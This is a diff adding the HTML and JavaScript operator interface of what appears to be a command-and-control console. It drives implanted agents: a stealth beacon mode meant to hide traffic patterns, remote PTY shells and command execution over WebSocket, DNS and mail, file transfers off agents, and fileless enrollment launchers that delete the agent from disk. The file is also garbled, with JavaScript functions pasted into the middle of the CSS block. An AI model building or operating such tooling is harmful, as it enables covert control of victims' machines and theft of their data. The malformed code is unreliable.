@@ -1,0 +1,1953 @@
+<!doctype html>
+<html lang="en" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>c2 console</title>
+<link rel="stylesheet" href="/api/xterm.css">
+<script src="/api/xterm.js"></script>
+<script src="/api/fit.js"></script>
+<style>
+  :root {
+    --rail: #101828;
+    --rail-hover: #1b2537;
+    --rail-active: #22304a;
+    --rail-text: #c9d2e0;
+    --rail-muted: #7d8899;
+    --bg: #f5f6f8;
+    --surface: #ffffff;
+    --surface-2: #fafbfc;
+    --surface-3: #f0f2f5;
+    --border: #e2e5ea;
+    --border-strong: #cdd3dc;
+    --text: #101828;
+    --muted: #667085;
+    --subtle: #98a2b3;
+    --accent: #1d4ed8;
+    --accent-hover: #1a43bb;
+    --accent-soft: #eef4ff;
+    --ok: #067647;
+    --ok-soft: #ecfdf3;
+    --warn: #b54708;
+    --warn-soft: #fffaeb;
+    --err: #b42318;
+    --err-soft: #fef3f2;
+    --radius: 6px;
+    --mono: ui-monospace, "Cascadia Mono", Consolas, "SFMono-Regular", monospace;
+    --sans: ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  }
+  [data-theme="dark"] {
+    --rail: #0b0e14;
+    --rail-hover: #141a24;
+    --rail-active: #1b2432;
+    --rail-text: #c2cbd9;
+    --rail-muted: #6d7787;
+    --bg: #0f1218;
+    --surface: #151a22;
+    --surface-2: #12161d;
+    --surface-3: #1b212b;
+    --border: #242b37;
+    --border-strong: #313a48;
+    --text: #e6e9ef;
+    --muted: #98a2b3;
+    --subtle: #6b7488;
+    --accent: #5b8cf7;
+    --accent-hover: #7aa2ff;
+    --accent-soft: #16213a;
+    --ok: #4ade80;
+    --ok-soft: #10241a;
+    --warn: #fbbf24;
+    --warn-soft: #2a2110;
+    --err: #f87171;
+    --err-soft: #2a1414;
+  }
+  * { box-sizing: border-box; }
+  html, body { height: 100%; }
+  body {
+    margin: 0; background: var(--bg); color: var(--text);
+    font: 13px/1.5 var(--sans); -webkit-font-smoothing: antialiased;
+  }
+  button, input, select, textarea { font: inherit; color: inherit; }
+  button { cursor: pointer; }
+  .mono { font-family: var(--mono); font-size: 12px; }
+  .muted { color: var(--muted); }
+  .subtle { color: var(--subtle); }
+  .nu { font-variant-numeric: tabular-nums; }
+
+  
+  .shell { display: grid; grid-template-columns: 212px 1fr; height: 100vh; overflow: hidden; }
+  .rail {
+    background: var(--rail); color: var(--rail-text); display: flex; flex-direction: column;
+    min-width: 0;
+  }
+  .brand { display: flex; align-items: center; gap: 10px; padding: 16px 16px 14px; border-bottom: 1px solid rgba(255,255,255,.06); }
+  .brand .mark {
+    width: 22px; height: 22px; border-radius: 5px; border: 1px solid rgba(255,255,255,.25);
+    display: grid; place-items: center; font: 600 11px/1 var(--mono); color: #fff;
+  }
+  .brand .name { font-size: 13px; font-weight: 600; letter-spacing: .2px; color: #fff; }
+  .brand .env { margin-left: auto; font-size: 10px; letter-spacing: .08em; text-transform: uppercase; color: var(--rail-muted); }
+  .nav { padding: 10px 8px; display: flex; flex-direction: column; gap: 2px; }
+  .nav-label { padding: 10px 10px 4px; font-size: 10px; letter-spacing: .1em; text-transform: uppercase; color: var(--rail-muted); }
+  .nav a {
+    display: flex; align-items: center; gap: 10px; padding: 8px 10px; border-radius: 5px;
+    color: var(--rail-text); font-size: 13px; text-decoration: none;
+  }
+  .nav a:hover { background: var(--rail-hover); }
+  .nav a.active { background: var(--rail-active); color: #fff; }
+  .nav a svg { width: 15px; height: 15px; stroke: currentColor; fill: none; stroke-width: 1.6; }
+  .nav a .count { margin-left: auto; font: 11px var(--mono); color: var(--rail-muted); }
+  .rail-foot { margin-top: auto; padding: 12px 14px; border-top: 1px solid rgba(255,255,255,.06); font-size: 11px; color: var(--rail-muted); }
+  .rail-foot .row { display: flex; align-items: center; gap: 8px; }
+  .dot { width: 7px; height: 7px; border-radius: 50%; display: inline-block; background: var(--subtle); flex: none; }
+  .dot.ok { background: #4ade80; } .dot.err { background: #f87171; }
+
+  .workspace { display: flex; flex-direction: column; min-width: 0; overflow: hidden; }
+  .topbar {
+    height: 52px; display: flex; align-items: center; gap: 12px; padding: 0 20px;
+    background: var(--surface); border-bottom: 1px solid var(--border);
+  }
+  .crumbs { font-size: 13px; color: var(--muted); }
+  .crumbs b { color: var(--text); font-weight: 600; }
+  .topbar .spacer { flex: 1; }
+  .search { position: relative; }
+  .search input {
+    width: 240px; height: 30px; padding: 0 10px 0 30px; border: 1px solid var(--border);
+    background: var(--surface-2); border-radius: var(--radius); outline: none;
+  }
+  .search input:focus { border-color: var(--accent); box-shadow: 0 0 0 3px var(--accent-soft); }
+  .search svg { position: absolute; left: 9px; top: 8px; width: 14px; height: 14px; stroke: var(--subtle); fill: none; stroke-width: 1.7; }
+  .icon-btn {
+    width: 30px; height: 30px; display: grid; place-items: center; border: 1px solid var(--border);
+    background: var(--surface); border-radius: var(--radius); color: var(--muted);
+  }
+  .icon-btn:hover { border-color: var(--border-strong); color: var(--text); }
+  .icon-btn svg { width: 15px; height: 15px; stroke: currentColor; fill: none; stroke-width: 1.6; }
+
+  .content { flex: 1; overflow: auto; padding: 20px; }
+  .view { display: none; }
+  .view.active { display: block; }
+  .view-head { display: flex; align-items: flex-end; gap: 12px; margin-bottom: 14px; }
+  .view-head h1 { font-size: 18px; font-weight: 600; margin: 0; letter-spacing: -.01em; }
+  .view-head .meta { color: var(--muted); font-size: 12px; padding-bottom: 2px; }
+  .view-head .actions { margin-left: auto; display: flex; gap: 8px; }
+  .fleet-bar { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 10px; }
+  .fleet-chip { display: inline-flex; align-items: center; gap: 6px; padding: 4px 10px; border-radius: 999px; border: 1px solid var(--border); background: var(--surface); color: var(--text); font-size: 12px; cursor: pointer; }
+  .fleet-chip .count { color: var(--subtle); font-size: 11px; }
+  .fleet-chip.on { border-color: var(--accent); color: var(--accent); background: rgba(29,78,216,.08); }
+  .btn.danger { color: #b42318; border-color: #e6b3ae; }
+  .btn.danger:hover { background: #fdf1f0; }
+  .term-wrap { height: 360px; background: #0b0f16; border: 1px solid var(--border); border-radius: 8px; padding: 8px; overflow: hidden; }
+  .term-wrap .xterm { height: 100%; }
+  .term-bar { display: flex; align-items: center; gap: 8px; margin: 6px 0; }
+  .term-bar .spacer { margin-left: auto; }
+  .cmd-box { font-family: var(--mono); font-size: 12px; background: var(--surface-3); border: 1px solid var(--border); border-radius: 6px; padding: 10px 12px; word-break: break-all; user-select: all; }
+
+  .tile { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; }
+  .tile-head { display: flex; align-items: center; gap: 10px; padding: 10px 14px; border-bottom: 1px solid var(--border); }
+  .tile-head h2 { font-size: 12px; font-weight: 600; letter-spacing: .06em; text-transform: uppercase; color: var(--muted); margin: 0; }
+
+  .toolbar { display: flex; align-items: center; gap: 8px; padding: 10px 14px; border-bottom: 1px solid var(--border); flex-wrap: wrap; }
+  select, .input {
+    height: 30px; padding: 0 9px; border: 1px solid var(--border); border-radius: var(--radius);
+    background: var(--surface); outline: none;
+  }
+  select:focus, .input:focus { border-color: var(--accent); box-shadow: 0 0 0 3px var(--accent-soft); }
+  .btn {
+    height: 30px; padding: 0 12px; border-radius: var(--radius); border: 1px solid var(--border);
+    background: var(--surface); color: var(--text); font-weight: 500;
+    display: inline-flex; align-items: center; gap: 6px; white-space: nowrap;
+  }
+  .btn:hover { border-color: var(--border-strong); background: var(--surface-2); }
+  .btn.primary { background: var(--accent); border-color: var(--accent); color: #fff; }
+  .btn.primary:hover { background: var(--accent-hover); border-color: var(--accent-hover); }
+  .btn.ghost { border-color: transparent; background: transparent; color: var(--muted); }
+  .btn.ghost:hover { background: var(--surface-3); color: var(--text); }
+  .btn:disabled { opacity: .5; cursor: not-allowed; }
+
+  table { width: 100%; border-collapse: collapse; }
+  thead th {
+    text-align: left; font-size: 11px; font-weight: 600; letter-spacing: .04em; text-transform: uppercase;
+    color: var(--muted); padding: 8px 14px; border-bottom: 1px solid var(--border); white-space: nowrap;
+    background: var(--surface-2);
+  }
+  tbody td { padding: 9px 14px; border-bottom: 1px solid var(--border); white-space: nowrap; }
+  tbody tr:hover td { background: var(--surface-2); }
+  tbody tr:last-child td { border-bottom: none; }
+  td.right, th.right { text-align: right; }
+  .cell-id { font: 12px var(--mono); color: var(--text); }
+  .cell-sub { display: block; font-size: 11px; color: var(--subtle); }
+  .row-actions { display: flex; gap: 6px; justify-content: flex-end; }
+
+  .pill {
+    display: inline-flex; align-items: center; gap: 6px; height: 21px; padding: 0 8px;
+    border: 1px solid var(--border); border-radius: 99px; font-size: 11px; color: var(--muted);
+    background: var(--surface-2);
+  }
+  .pill.ok { color: var(--ok); background: var(--ok-soft); border-color: rgba(6,118,71,.25); }
+  .pill.warn { color: var(--warn); background: var(--warn-soft); border-color: rgba(181,71,8,.25); }
+  .pill.err { color: var(--err); background: var(--err-soft); border-color: rgba(180,35,24,.25); }
+  .pill .dot { width: 6px; height: 6px; }
+  .tag { display: inline-block; padding: 0 6px; height: 19px; line-height: 18px; border: 1px solid var(--border); border-radius: 4px; font-size: 11px; color: var(--muted); margin-right: 4px; background: var(--surface-2); }
+  .tsp { font: 600 10.5px var(--mono); letter-spacing: .05em; text-transform: uppercase; color: var(--muted); }
+
+  .empty { padding: 28px 16px; text-align: center; color: var(--subtle); font-size: 12.5px; }
+  .progress { height: 4px; background: var(--surface-3); border-radius: 99px; overflow: hidden; min-width: 90px; }
+  .progress > i { display: block; height: 100%; background: var(--accent); }
+
+  
+  .drawer {
+    position: fixed; top: 0; right: 0; height: 100vh; width: 440px; max-width: 92vw;
+    background: var(--surface); border-left: 1px solid var(--border);
+    transform: translateX(102%); transition: transform .18s ease; z-index: 40;
+    display: flex; flex-direction: column;
+  }
+  .drawer.open { transform: none; box-shadow: -16px 0 32px rgba(16,24,40,.08); }
+  .drawer-head { display: flex; align-items: center; gap: 10px; padding: 14px 16px; border-bottom: 1px solid var(--border); }
+  .drawer-head h3 { margin: 0; font-size: 14px; font-weight: 600; }
+  .drawer-head .sub { color: var(--muted); font-size: 12px; }
+  .drawer-head .close { margin-left: auto; }
+  .drawer-body { padding: 16px; overflow: auto; flex: 1; }
+  .drawer-foot { padding: 12px 16px; border-top: 1px solid var(--border); display: flex; gap: 8px; justify-content: flex-end; }
+  .field { margin-bottom: 14px; }
+  .field label { display: block; font-size: 12px; color: var(--muted); margin-bottom: 5px; }
+  .field .input, .field select, .field textarea { width: 100%; }
+  textarea.input { min-height: 84px; padding: 8px 9px; resize: vertical; font-family: var(--mono); font-size: 12px; }
+  .field-row { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+  .kv { display: grid; grid-template-columns: 120px 1fr; gap: 6px 12px; font-size: 12.5px; margin: 0 0 16px; }
+  .kv dt { color: var(--muted); }
+  .kv dd { margin: 0; }
+  .section-label { font-size: 11px; letter-spacing: .08em; text-transform: uppercase; color: var(--subtle); margin: 18px 0 8px; }
+  .segmented { display: inline-flex; border: 1px solid var(--border); border-radius: var(--radius); overflow: hidden; }
+  .segmented button { border: none; background: var(--surface); padding: 6px 11px; font-size: 12px; color: var(--muted); }
+  .segmented button + button { border-left: 1px solid var(--border); }
+  .segmented button.on { background: var(--accent-soft); color: var(--accent); font-weight: 600; }
+  .overlay { position: fixed; inset: 0; background: rgba(16,24,40,.28); opacity: 0; pointer-events: none; transition: opacity .18s; z-index: 35; }
+  .overlay.on { opacity: 1; pointer-events: auto; }
+
+  
+function tagEditor(agent) {
+  const wrap = el("div");
+  const chips = el("div", { style: "display:flex;gap:6px;flex-wrap:wrap;margin-bottom:8px" });
+  const render = () => {
+    chips.replaceChildren();
+    for (const tag of agent.tags || []) {
+      const chip = el("span", { class: "tag" }, [
+        el("span", { text: tag }),
+        el("button", {
+          class: "tag-x", text: "×", style: "margin-left:6px;border:0;background:none;cursor:pointer;color:inherit",
+          onclick: () => saveTags(agent.id, (agent.tags || []).filter((value) => value !== tag)),
+        }),
+      ]);
+      chips.appendChild(chip);
+    }
+    if (!(agent.tags || []).length) chips.appendChild(el("span", { class: "muted", text: "no tags" }));
+  };
+  render();
+  wrap.appendChild(chips);
+  const row = el("div", { style: "display:flex;gap:6px" });
+  const input = el("input", { class: "input", placeholder: "add tag", style: "flex:1" });
+  const add = el("button", {
+    class: "btn", text: "Add",
+    onclick: () => {
+      const tag = input.value.trim().toLowerCase();
+      if (!tag) return;
+      const next = Array.from(new Set([...(agent.tags || []), tag]));
+      saveTags(agent.id, next);
+    },
+  });
+  input.addEventListener("keydown", (event) => { if (event.key === "Enter") add.click(); });
+  row.appendChild(input);
+  row.appendChild(add);
+  wrap.appendChild(row);
+  return wrap;
+}
+
+async function saveTags(agentId, tags) {
+  try {
+    await api("/api/agents/" + encodeURIComponent(agentId) + "/tags", {
+      method: "POST",
+      body: JSON.stringify({ tags }),
+    });
+    toast("tags updated", "ok");
+    await refreshAgents();
+    const updated = state.agents.find((agent) => agent.id === agentId);
+    if (updated) openAgent(updated);
+  } catch (error) { toast("Tags failed: " + error.message, "err"); }
+}
+
+
+function beaconEditor(agent) {
+  const wrap = el("div");
+  let mode = agent.beaconMode === "stealth" ? "stealth" : "periodic";
+  const seg = el("div", { class: "segmented" });
+  const buttons = {};
+  for (const kind of ["periodic", "stealth"]) {
+    buttons[kind] = el("button", {
+      class: mode === kind ? "on" : "",
+      text: kind,
+      onclick: () => {
+        mode = kind;
+        for (const key of Object.keys(buttons)) buttons[key].className = key === mode ? "on" : "";
+      },
+    });
+    seg.appendChild(buttons[kind]);
+  }
+  wrap.appendChild(el("div", { class: "field" }, [el("label", { text: "Mode" }), seg]));
+  const secs = el("input", { class: "input", type: "number", min: "5", max: "86400", value: String(agent.beaconSecs || 60) });
+  wrap.appendChild(el("div", { class: "field", style: "margin-top:10px" }, [
+    el("label", { text: "Interval (seconds)" }),
+    secs,
+  ]));
+  wrap.appendChild(el("p", { class: "muted", text: "Sent only while no channel is up. Stealth pings at random moments so the traffic has no rhythm." }));
+  const apply = el("button", { class: "btn", text: "Apply beacon" });
+  apply.onclick = async () => {
+    try {
+      await api("/api/agents/" + encodeURIComponent(agent.id) + "/beacon", {
+        method: "POST",
+        body: JSON.stringify({ mode, intervalSec: Number(secs.value) || 60 }),
+      });
+      toast(agent.id + ": beacon " + mode, "ok");
+      refreshAgents();
+    } catch (error) { toast("Beacon update failed: " + error.message, "err"); }
+  };
+  wrap.appendChild(apply);
+  return wrap;
+}
+
+
+let activeTerm = null;
+
+function closeTerminal() {
+  if (!activeTerm) return;
+  try { if (activeTerm.socket) activeTerm.socket.close(); } catch (error) {  }
+  try { activeTerm.term.dispose(); } catch (error) {  }
+  activeTerm = null;
+}
+
+function newTerminal(convertEol) {
+  const term = new Terminal({
+    convertEol,
+    cursorBlink: true,
+    fontSize: 12.5,
+    fontFamily: '"Cascadia Mono", "JetBrains Mono", Consolas, monospace',
+    theme: { background: "#0b0f16", foreground: "#d7dee9", cursor: "#7aa2ff", selectionBackground: "#25324a" },
+    scrollback: 4000,
+  });
+  const fit = new FitAddon.FitAddon();
+  term.loadAddon(fit);
+  return { term, fit };
+}
+
+function mountTerminal(mount, agent) {
+  closeTerminal();
+  const isPty = String(agent.transport || "").indexOf("ws") === 0;
+  const bar = el("div", { class: "term-bar" });
+  const badge = el("span", { class: "tag", text: isPty ? "pty" : "line" });
+  bar.appendChild(badge);
+  const hint = el("span", { class: "muted", text: isPty ? "interactive shell over websocket" : "command / response over " + agent.transport });
+  bar.appendChild(hint);
+  const spacer = el("span", { class: "spacer" });
+  bar.appendChild(spacer);
+  const wrap = el("div", { class: "term-wrap" });
+  const connect = el("button", { class: "btn primary", text: isPty ? "Open PTY" : "Connect" });
+  bar.appendChild(connect);
+  mount.appendChild(bar);
+  mount.appendChild(wrap);
+
+  const { term, fit } = newTerminal(!isPty);
+  term.open(wrap);
+  try { fit.fit(); } catch (error) {  }
+  window.addEventListener("resize", () => { try { fit.fit(); } catch (error) {  } });
+  term.writeln("\x1b[2m" + agent.id + " · " + agent.transport + "\x1b[0m");
+  if (!agent.online) {
+    term.writeln("\x1b[33magent is offline\x1b[0m");
+  } else if (!isPty) {
+    term.writeln("\x1b[2mtype a command, Enter runs it on the agent\x1b[0m");
+    startLineConsole(term, agent);
+    connect.textContent = "Clear";
+    connect.onclick = () => term.clear();
+    connect.classList.remove("primary");
+  }
+  activeTerm = { term, socket: null };
+
+  if (isPty) {
+    connect.onclick = () => {
+      if (!agent.online) { toast("agent is offline"); return; }
+      startPty(term, fit, agent, connect, badge);
+    };
+  }
+}
+
+function startLineConsole(term, agent) {
+  let buffer = "";
+  const prompt = () => term.write("\r\n\x1b[36m$\x1b[0m ");
+  prompt();
+  term.onData(async (data) => {
+    for (const ch of data) {
+      if (ch === "\r") {
+        const command = buffer.trim();
+        buffer = "";
+        if (!command) { prompt(); continue; }
+        term.write("\r\n");
+        await execLine(term, agent.id, command);
+        prompt();
+      } else if (ch === "\u007f") {
+        if (buffer) { buffer = buffer.slice(0, -1); term.write("\b \b"); }
+      } else if (ch >= " ") {
+        buffer += ch;
+        term.write(ch);
+      }
+    }
+  });
+}
+
+async function execLine(term, agentId, command) {
+  try {
+    const result = await api("/api/agents/" + encodeURIComponent(agentId) + "/run", {
+      method: "POST",
+      body: JSON.stringify({ cmd: command }),
+    });
+    const finished = await waitTask(result.task);
+    if (!finished) { term.writeln("\x1b[31mtimeout waiting for the agent\x1b[0m"); return; }
+    const output = String(finished.output || "").replace(/\r\n/g, "\n").replace(/\n/g, "\r\n");
+    if (output) term.write(output);
+    if (!output.endsWith("\r\n") && output) term.write("\r\n");
+    term.writeln("\x1b[2m[" + finished.state + " · exit " + (finished.exitCode === null ? "-" : finished.exitCode) + "]\x1b[0m");
+  } catch (error) {
+    term.writeln("\x1b[31m" + error.message + "\x1b[0m");
+  }
+}
+
+function startPty(term, fit, agent, button, badge) {
+  try { fit.fit(); } catch (error) {  }
+  const scheme = location.protocol === "https:" ? "wss" : "ws";
+  const url = scheme + "://" + location.host + "/api/agents/" + encodeURIComponent(agent.id) +
+    "/pty?token=" + encodeURIComponent(state.token) + "&cols=" + term.cols + "&rows=" + term.rows;
+  const socket = new WebSocket(url);
+  socket.binaryType = "arraybuffer";
+  if (activeTerm) activeTerm.socket = socket;
+  button.textContent = "Disconnect";
+  button.classList.remove("primary");
+  button.onclick = () => socket.close();
+  socket.onopen = () => {
+    badge.textContent = "pty live";
+    term.focus();
+  };
+  socket.onmessage = (event) => {
+    if (typeof event.data === "string") {
+      try {
+        const value = JSON.parse(event.data);
+        if (value.type === "admin-session-mode") {
+          term.writeln("\r\n\x1b[33mtransport changed to " + value.transport + " (" + value.mode + "); reopening the terminal\x1b[0m");
+          socket.close();
+          setTimeout(() => refreshAgents(), 400);
+        }
+      } catch (error) {  }
+      return;
+    }
+    term.write(new Uint8Array(event.data));
+  };
+  socket.onclose = () => {
+    button.textContent = "Open PTY";
+    button.classList.add("primary");
+    badge.textContent = "pty";
+    button.onclick = () => startPty(term, fit, state.agents.find((row) => row.id === agent.id) || agent, button, badge);
+    term.writeln("\r\n\x1b[2m[session closed]\x1b[0m");
+  };
+  socket.onerror = () => term.writeln("\r\n\x1b[31m[terminal connection failed]\x1b[0m");
+  term.onData((data) => { if (socket.readyState === WebSocket.OPEN) socket.send(new TextEncoder().encode(data)); });
+  term.onResize(({ cols, rows }) => {
+    if (socket.readyState === WebSocket.OPEN) socket.send(JSON.stringify({ type: "resize", cols, rows }));
+  });
+}
+
+
+  .dock {
+    position: fixed; left: 212px; right: 0; bottom: 0; height: 260px; background: var(--surface);
+    border-top: 1px solid var(--border); transform: translateY(102%); transition: transform .18s ease; z-index: 30;
+    display: flex; flex-direction: column;
+  }
+  .dock.open { transform: none; box-shadow: 0 -12px 32px rgba(16,24,40,.07); }
+  .dock-head { display: flex; align-items: center; gap: 10px; padding: 9px 14px; border-bottom: 1px solid var(--border); }
+  .dock-head .title { font-size: 12px; font-weight: 600; }
+  .dock-head .spacer { flex: 1; }
+  .dock pre {
+    margin: 0; padding: 12px 14px; flex: 1; overflow: auto; background: var(--surface-2);
+    font: 12px/1.55 var(--mono); white-space: pre-wrap; word-break: break-word;
+  }
+  .dock .log-meta { font-size: 11px; color: var(--subtle); }
+
+  
+  .toasts { position: fixed; right: 16px; bottom: 16px; display: flex; flex-direction: column; gap: 8px; z-index: 60; }
+  .toast {
+    background: var(--surface); border: 1px solid var(--border); border-left: 3px solid var(--accent);
+    padding: 9px 12px; border-radius: 5px; font-size: 12.5px; min-width: 240px; box-shadow: 0 6px 18px rgba(16,24,40,.08);
+  }
+  .toast.err { border-left-color: var(--err); }
+  .toast.ok { border-left-color: var(--ok); }
+
+  
+  .gate { position: fixed; inset: 0; display: grid; place-items: center; background: var(--bg); z-index: 80; }
+  .gate .card { width: 360px; background: var(--surface); border: 1px solid var(--border); border-radius: 8px; padding: 22px; }
+  .gate h1 { font-size: 15px; margin: 0 0 4px; }
+  .gate p { margin: 0 0 16px; color: var(--muted); font-size: 12.5px; }
+  .gate .input { width: 100%; margin-bottom: 10px; }
+  .gate .btn { width: 100%; justify-content: center; }
+
+  @media (max-width: 980px) {
+    .shell { grid-template-columns: 64px 1fr; }
+    .brand .name, .brand .env, .nav a span, .nav-label, .rail-foot { display: none; }
+    .nav a { justify-content: center; }
+    .dock { left: 64px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="gate" id="gate">
+  <div class="card">
+    <h1>c2 console</h1>
+    <p>Enter the operator token configured with <span class="mono">--ui-token</span>.</p>
+    <input class="input" id="gate-token" type="password" placeholder="operator token" autocomplete="current-password">
+    <button class="btn primary" id="gate-connect">Connect</button>
+    <p id="gate-error" style="margin:10px 0 0;color:var(--err);display:none"></p>
+  </div>
+</div>
+
+<div class="shell">
+  <aside class="rail">
+    <div class="brand">
+      <div class="mark">c2</div>
+      <div class="name">console</div>
+      <div class="env">lab</div>
+    </div>
+    <nav class="nav">
+      <div class="nav-label">Fleet</div>
+      <a href="#/agents" data-view="agents" class="active">
+        <svg viewBox="0 0 24 24"><rect x="4" y="5" width="16" height="5" rx="1.5"/><rect x="4" y="14" width="16" height="5" rx="1.5"/></svg>
+        <span>Agents</span><span class="count" id="nav-agents"></span>
+      </a>
+      <a href="#/mesh" data-view="mesh">
+        <svg viewBox="0 0 24 24"><circle cx="6" cy="7" r="2.2"/><circle cx="18" cy="7" r="2.2"/><circle cx="12" cy="17" r="2.2"/><path d="M8 8.4l2.6 6.4M16 8.4l-2.6 6.4M8.2 7h7.6"/></svg>
+        <span>Mesh</span><span class="count" id="nav-mesh"></span>
+      </a>
+      <a href="#/topics" data-view="topics">
+        <svg viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h10"/><circle cx="19" cy="17" r="1.4"/></svg>
+        <span>Topics</span><span class="count" id="nav-topics"></span>
+      </a>
+      <a href="#/downloads" data-view="downloads">
+        <svg viewBox="0 0 24 24"><path d="M12 4v10m0 0 3.5-3.5M12 14l-3.5-3.5"/><path d="M5 17v2h14v-2"/></svg>
+        <span>Transfers</span><span class="count" id="nav-downloads"></span>
+      </a>
+      <div class="nav-label">Control</div>
+      <a href="#/provisioning" data-view="provisioning">
+        <svg viewBox="0 0 24 24"><path d="M6 4h12M12 4v6m0 0-3 3m3-3 3 3M6 20h12M9 20l3-6 3 6"/></svg>
+        <span>Provisioning</span>
+      </a>
+      <a href="#/settings" data-view="settings">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="2.6"/><path d="M12 4.5v2.2M12 17.3v2.2M4.5 12h2.2M17.3 12h2.2M6.7 6.7l1.6 1.6M15.7 15.7l1.6 1.6M17.3 6.7l-1.6 1.6M8.3 15.7l-1.6 1.6"/></svg>
+        <span>Settings</span>
+      </a>
+    </nav>
+    <div class="rail-foot">
+      <div class="row"><span class="dot" id="conn-dot"></span><span id="conn-text">connecting</span></div>
+      <div class="row" style="margin-top:6px" id="build-text"></div>
+    </div>
+  </aside>
+
+  <div class="workspace">
+    <header class="topbar">
+      <div class="crumbs"><b id="crumb">Agents</b></div>
+      <div class="spacer"></div>
+      <div class="search">
+        <svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="6"/><path d="m20 20-3.5-3.5"/></svg>
+        <input id="search" placeholder="Filter…  ( / )" autocomplete="off">
+      </div>
+      <button class="icon-btn" id="refresh" title="Refresh (r)">
+        <svg viewBox="0 0 24 24"><path d="M20 11a8 8 0 1 0-2.3 5.6"/><path d="M20 5v6h-6"/></svg>
+      </button>
+      <button class="icon-btn" id="theme" title="Theme">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="3.2"/><path d="M12 3v2M12 19v2M3 12h2M19 12h2M5.6 5.6 7 7M17 17l1.4 1.4M18.4 5.6 17 7M7 17l-1.4 1.4"/></svg>
+      </button>
+      <button class="icon-btn" id="logout" title="Change token">
+        <svg viewBox="0 0 24 24"><path d="M10 6H6a2 2 0 0 0-2 2v8a2 2 0 0 0 2 2h4"/><path d="M15 8l4 4-4 4M19 12H9"/></svg>
+      </button>
+    </header>
+
+    <div class="content">
+      <section class="view active" id="view-agents">
+        <div class="view-head">
+          <h1>Agents</h1>
+          <div class="meta" id="agents-meta">—</div>
+          <div class="actions">
+            <button class="btn" id="agents-all-run" title="Run a command on the selected group">Run command</button>
+            <button class="btn primary" id="agents-list">Refresh</button>
+          </div>
+        </div>
+        <div class="fleet-bar" id="fleet-bar"></div>
+        <div class="tile">
+          <div class="toolbar">
+            <select id="agents-filter">
+              <option value="">All transports</option>
+              <option value="ws">WebSocket</option>
+              <option value="poll">Pull</option>
+              <option value="dns">DNS</option>
+              <option value="mail">Mail</option>
+            </select>
+            <select id="agents-status">
+              <option value="">Any status</option>
+              <option value="online">Online</option>
+              <option value="offline">Offline</option>
+            </select>
+            <span class="muted" id="agents-count"></span>
+          </div>
+          <table id="agents-table">
+            <thead><tr>
+              <th>Agent</th><th>Host</th><th>User</th><th>Transport</th><th>Status</th><th>Tags</th><th class="right">Actions</th>
+            </tr></thead>
+            <tbody></tbody>
+          </table>
+          <div class="empty" id="agents-empty" style="display:none">No agents match the current filter.</div>
+        </div>
+      </section>
+
+      <section class="view" id="view-mesh">
+        <div class="view-head">
+          <h1>Mesh</h1>
+          <div class="meta" id="mesh-meta">—</div>
+          <div class="actions"><button class="btn" id="mesh-refresh">Refresh</button></div>
+        </div>
+        <div id="mesh-nodes"></div>
+        <div class="empty" id="mesh-empty" style="display:none">Mesh is disabled. Set a shared key in the [mesh] config section.</div>
+      </section>
+
+      <section class="view" id="view-topics">
+        <div class="view-head">
+          <h1>Topics</h1>
+          <div class="meta" id="topics-meta">—</div>
+          <div class="actions">
+            <button class="btn primary" id="topics-publish">Publish</button>
+          </div>
+        </div>
+        <div class="tile">
+          <table id="topics-table">
+            <thead><tr>
+              <th>Topic</th><th class="right">Messages</th><th class="right">Latest</th><th class="right">Subscribers</th><th class="right">Actions</th>
+            </tr></thead>
+            <tbody></tbody>
+          </table>
+          <div class="empty" id="topics-empty" style="display:none">No topics yet. Publish a message to create one.</div>
+        </div>
+      </section>
+
+      <section class="view" id="view-downloads">
+        <div class="view-head">
+          <h1>Transfers</h1>
+          <div class="meta" id="downloads-meta">—</div>
+          <div class="actions">
+            <button class="btn primary" id="downloads-new">New transfer</button>
+          </div>
+        </div>
+        <div class="tile">
+          <table id="downloads-table">
+            <thead><tr>
+              <th class="right">ID</th><th>Agent</th><th>File</th><th>State</th><th>Progress</th><th class="right">Size</th><th>Saved</th>
+            </tr></thead>
+            <tbody></tbody>
+          </table>
+          <div class="empty" id="downloads-empty" style="display:none">No transfers yet.</div>
+        </div>
+      </section>
+
+      <section class="view" id="view-provisioning">
+        <div class="view-head">
+          <h1>Provisioning</h1>
+          <div class="meta">Transport assigned to each agent. A change pushes to a live agent immediately.</div>
+        </div>
+        <div class="tile" style="margin-bottom:16px">
+          <div class="tile-head">
+            <h2>Enrollment</h2>
+            <div style="margin-left:auto"><button class="btn primary" id="enroll-new">New agent</button></div>
+          </div>
+          <div id="enroll-token" style="display:none;padding:14px 16px;border-bottom:1px solid var(--border)">
+            <div class="segmented" id="enroll-mode" style="margin-bottom:8px">
+              <button class="on" data-mode="windows">Windows · staged</button>
+              <button data-mode="linux">Linux · memfd</button>
+              <button data-mode="plain">Binary</button>
+            </div>
+            <div class="muted" style="margin-bottom:6px">One-time token, the server's pinned key, nothing else. The staged launchers download the agent and delete it from disk.</div>
+            <div class="cmd-box" id="enroll-command"></div>
+            <div style="display:flex;gap:8px;margin-top:10px">
+              <button class="btn" id="enroll-copy">Copy command</button>
+              <span class="muted" id="enroll-note"></span>
+            </div>
+          </div>
+          <table id="sessions-table">
+            <thead><tr>
+              <th>Agent</th><th>Machine</th><th>Expires</th><th class="right">Actions</th>
+            </tr></thead>
+            <tbody></tbody>
+          </table>
+          <div class="empty" id="sessions-empty" style="display:none">No live sessions.</div>
+        </div>
+        <div class="tile">
+          <table id="prov-table">
+            <thead><tr>
+              <th>Agent</th><th>Transport</th><th>Config</th><th>Updated</th><th class="right">Actions</th>
+            </tr></thead>
+            <tbody></tbody>
+          </table>
+        </div>
+      </section>
+
+      <section class="view" id="view-settings">
+        <div class="view-head"><h1>Settings</h1></div>
+        <div class="tile" style="max-width:560px">
+          <div class="tile-head"><h2>Session</h2></div>
+          <div style="padding:16px">
+            <div class="field">
+              <label>Operator token</label>
+              <input class="input" id="settings-token" type="password" placeholder="token">
+            </div>
+            <div style="display:flex;gap:8px">
+              <button class="btn primary" id="settings-save">Save token</button>
+              <button class="btn" id="settings-clear">Forget token</button>
+            </div>
